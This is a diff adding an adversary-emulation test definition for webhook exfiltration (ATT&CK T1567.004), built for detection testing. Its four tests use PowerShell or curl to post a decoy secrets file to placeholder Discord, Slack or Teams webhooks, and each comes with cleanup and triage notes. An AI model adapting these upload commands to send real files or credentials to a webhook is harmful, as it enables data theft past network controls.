@@ -1,0 +1,234 @@
+attack_technique: T1567.004
+display_name: 'Exfiltration Over Web Service: Exfiltration Over Webhook'
+tactics:
+  - exfiltration
+description: 'Adversaries send stolen data to webhooks of chat and automation services (Discord, Slack, Teams, Telegram
+  bots): one HTTPS POST to a trusted, widely allowed domain, with no infrastructure of their own.'
+defenses:
+  - Allowing webhook domains only from the hosts and accounts that need them.
+  - TLS inspection or proxy logs that show webhook paths.
+  - Alerting on webhook posts from servers and from scripting engines.
+tests:
+  - id: 946d4802-27a8-4e12-bdd6-56b1fde50d3c
+    name: Staged data posted to a Discord webhook with PowerShell
+    description: Writes a decoy secrets file and posts its contents as a message to a Discord webhook with PowerShell.
+    source:
+      type: art
+      art_guid: f0057c81-24dc-4a2e-b658-5809c242180b
+      art_name: Exfiltrate staged data to a Discord webhook (PowerShell)
+      changes: The staged file holds only a decoy line and goes to a private location; ART's placeholder webhook URL
+        is kept as the default (the service answers with an error, but the connection and upload still happen); set
+        webhook_url to a webhook you own to see the message arrive; success checks the service answered (any HTTP
+        status); cleanup is verified.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: common
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: internet
+    input_arguments:
+      webhook_url:
+        description: Discord webhook.
+        type: url
+        default: https://discord.com/api/webhooks/000000000000000000/ReplaceWithYourWebhookToken
+      staged_file:
+        description: Decoy file.
+        type: path
+        default: $env:TEMP\simtest-T1567.004_loot.txt
+    execute:
+      shell: powershell
+      command: |
+        "SimTest T1567.004 decoy: secrets, api keys, passwords" | Out-File -FilePath "#{staged_file}" -Encoding ascii
+        $body = @{ content = (Get-Content -Raw "#{staged_file}") } | ConvertTo-Json
+        try { $r = Invoke-WebRequest -Uri "#{webhook_url}" -Method Post -ContentType 'application/json' -Body $body -UseBasicParsing -ErrorAction Stop; $code = [int]$r.StatusCode }
+        catch { if ($_.Exception.Response) { $code = [int]$_.Exception.Response.StatusCode } else { Write-Error "no answer from the webhook service: $($_.Exception.Message)"; exit 1 } }
+        Write-Output "webhook service answered HTTP $code"
+        exit 0
+    success_criteria: The webhook service answers (any HTTP status).
+    cleanup:
+      shell: powershell
+      command: |
+        Remove-Item -Path "#{staged_file}" -Force -ErrorAction SilentlyContinue
+      verify: if (Test-Path "#{staged_file}") { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: HTTPS POSTs from scripts or command-line tools (powershell, curl) to discord.com/api/webhooks, hooks.slack.com/services
+        or *.webhook.office.com, especially from servers or after file collection.
+      false_positives: Monitoring and CI tools post alerts to Slack and Teams webhooks; they come from known service
+        hosts and accounts.
+    references:
+      - https://attack.mitre.org/techniques/T1567/004/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1567.004/T1567.004.yaml
+
+  - id: 8fb1ef20-f25d-4955-9fb5-a09fca13d62c
+    name: Staged file uploaded to a Discord webhook with curl
+    description: Writes a decoy secrets file and uploads it as an attachment to a Discord webhook with curl -F.
+    source:
+      type: art
+      art_guid: 40c44d16-bb49-4d14-aafa-f9ba7e6e6c5b
+      art_name: Exfiltrate staged file to a Discord webhook with curl (bash)
+      changes: The staged file holds only a decoy line and goes to a private location; ART's placeholder webhook URL
+        is kept as the default (the service answers with an error, but the connection and upload still happen); set
+        webhook_url to a webhook you own to see the message arrive; success checks the service answered (any HTTP
+        status); cleanup is verified.
+    platforms:
+      - linux
+      - macos
+    privilege: user
+    prevalence: common
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: internet
+    input_arguments:
+      webhook_url:
+        description: Discord webhook.
+        type: url
+        default: https://discord.com/api/webhooks/000000000000000000/ReplaceWithYourWebhookToken
+      staged_file:
+        description: Decoy file.
+        type: path
+        default: ${TMPDIR:-/tmp}/simtest-T1567.004_loot.txt
+    dependencies:
+      - check: command -v curl >/dev/null 2>&1
+        shell: sh
+        description: curl is installed
+    execute:
+      shell: bash
+      command: |
+        umask 077
+        echo "SimTest T1567.004 decoy: secrets, api keys, passwords" > "#{staged_file}"
+        code=$(curl -s -o /dev/null -w "%{http_code}" -F "file=@#{staged_file}" "#{webhook_url}")
+        echo "webhook service answered HTTP $code"
+        [ "$code" != "000" ] || exit 1
+    success_criteria: The webhook service answers (any HTTP status).
+    cleanup:
+      shell: sh
+      command: rm -f "#{staged_file}"
+      verify: '[ ! -e "#{staged_file}" ]'
+    analyst_notes:
+      triage: HTTPS POSTs from scripts or command-line tools (powershell, curl) to discord.com/api/webhooks, hooks.slack.com/services
+        or *.webhook.office.com, especially from servers or after file collection.
+      false_positives: Monitoring and CI tools post alerts to Slack and Teams webhooks; they come from known service
+        hosts and accounts.
+    references:
+      - https://attack.mitre.org/techniques/T1567/004/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1567.004/T1567.004.yaml
+
+  - id: 96bf2641-3d37-49ee-917d-f74de2a6c079
+    name: Staged data posted to a Slack webhook with curl
+    description: Writes a decoy secrets file and posts its contents as JSON to a Slack incoming webhook with curl.
+    source:
+      type: art
+      art_guid: c666acd6-6ff5-4d28-9490-195d89cd4337
+      art_name: Exfiltrate staged data to a Slack webhook with curl (sh)
+      changes: The staged file holds only a decoy line and goes to a private location; ART's placeholder webhook URL
+        is kept as the default (the service answers with an error, but the connection and upload still happen); set
+        webhook_url to a webhook you own to see the message arrive; success checks the service answered (any HTTP
+        status); cleanup is verified.
+    platforms:
+      - linux
+      - macos
+    privilege: user
+    prevalence: common
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: internet
+    input_arguments:
+      webhook_url:
+        description: Slack incoming webhook.
+        type: url
+        default: https://hooks.slack.com/services/T00000000/B00000000/ReplaceWithYourWebhookToken
+      staged_file:
+        description: Decoy file.
+        type: path
+        default: ${TMPDIR:-/tmp}/simtest-T1567.004_loot.txt
+    dependencies:
+      - check: command -v curl >/dev/null 2>&1
+        shell: sh
+        description: curl is installed
+    execute:
+      shell: sh
+      command: |
+        umask 077
+        echo "SimTest T1567.004 decoy: secrets, api keys, passwords" > "#{staged_file}"
+        code=$(curl -s -o /dev/null -w "%{http_code}" -X POST -H "Content-type: application/json" --data "{\"text\":\"$(cat "#{staged_file}")\"}" "#{webhook_url}")
+        echo "webhook service answered HTTP $code"
+        [ "$code" != "000" ] || exit 1
+    success_criteria: The webhook service answers (any HTTP status).
+    cleanup:
+      shell: sh
+      command: rm -f "#{staged_file}"
+      verify: '[ ! -e "#{staged_file}" ]'
+    analyst_notes:
+      triage: HTTPS POSTs from scripts or command-line tools (powershell, curl) to discord.com/api/webhooks, hooks.slack.com/services
+        or *.webhook.office.com, especially from servers or after file collection.
+      false_positives: Monitoring and CI tools post alerts to Slack and Teams webhooks; they come from known service
+        hosts and accounts.
+    references:
+      - https://attack.mitre.org/techniques/T1567/004/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1567.004/T1567.004.yaml
+
+  - id: b77a63aa-1aa7-424f-b831-9fe32bef08cc
+    name: Staged data posted to a Microsoft Teams webhook with PowerShell
+    description: Writes a decoy secrets file and posts its contents as a message to a Microsoft Teams incoming webhook
+      with PowerShell.
+    source:
+      type: art
+      art_guid: 35ad6590-2207-4b14-bf8f-9899470d7156
+      art_name: Exfiltrate staged data to a Microsoft Teams webhook (PowerShell)
+      changes: The staged file holds only a decoy line and goes to a private location; ART's placeholder webhook URL
+        is kept as the default (the service answers with an error, but the connection and upload still happen); set
+        webhook_url to a webhook you own to see the message arrive; success checks the service answered (any HTTP
+        status); cleanup is verified. If the placeholder host does not resolve on your network the test fails with
+        a clear message; set webhook_url to a real webhook.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: common
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: internet
+    input_arguments:
+      webhook_url:
+        description: Teams incoming webhook.
+        type: url
+        default: https://example.webhook.office.com/webhookb2/00000000-0000-0000-0000-000000000000@00000000-0000-0000-0000-000000000000/IncomingWebhook/ReplaceWithYourWebhookToken
+      staged_file:
+        description: Decoy file.
+        type: path
+        default: $env:TEMP\simtest-T1567.004_loot.txt
+    execute:
+      shell: powershell
+      command: |
+        "SimTest T1567.004 decoy: secrets, api keys, passwords" | Out-File -FilePath "#{staged_file}" -Encoding ascii
+        $body = @{ text = (Get-Content -Raw "#{staged_file}") } | ConvertTo-Json
+        try { $r = Invoke-WebRequest -Uri "#{webhook_url}" -Method Post -ContentType 'application/json' -Body $body -UseBasicParsing -ErrorAction Stop; $code = [int]$r.StatusCode }
+        catch { if ($_.Exception.Response) { $code = [int]$_.Exception.Response.StatusCode } else { Write-Error "no answer from the webhook service: $($_.Exception.Message)"; exit 1 } }
+        Write-Output "webhook service answered HTTP $code"
+        exit 0
+    success_criteria: The webhook service answers (any HTTP status).
+    cleanup:
+      shell: powershell
+      command: |
+        Remove-Item -Path "#{staged_file}" -Force -ErrorAction SilentlyContinue
+      verify: if (Test-Path "#{staged_file}") { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: HTTPS POSTs from scripts or command-line tools (powershell, curl) to discord.com/api/webhooks, hooks.slack.com/services
+        or *.webhook.office.com, especially from servers or after file collection.
+      false_positives: Monitoring and CI tools post alerts to Slack and Teams webhooks; they come from known service
+        hosts and accounts.
+    references:
+      - https://attack.mitre.org/techniques/T1567/004/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1567.004/T1567.004.yaml
